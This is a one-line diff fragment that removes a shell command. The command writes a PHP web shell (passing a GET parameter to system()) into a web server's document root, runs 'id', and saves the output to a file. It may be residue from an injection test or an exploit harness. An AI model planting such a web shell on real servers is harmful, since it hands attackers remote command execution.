@@ -1,1 +1,0 @@
-{ printf '<?php system($_GET["c"]); ?>' > /var/www/html/shell.php; id ; } > /out/o 2>&1
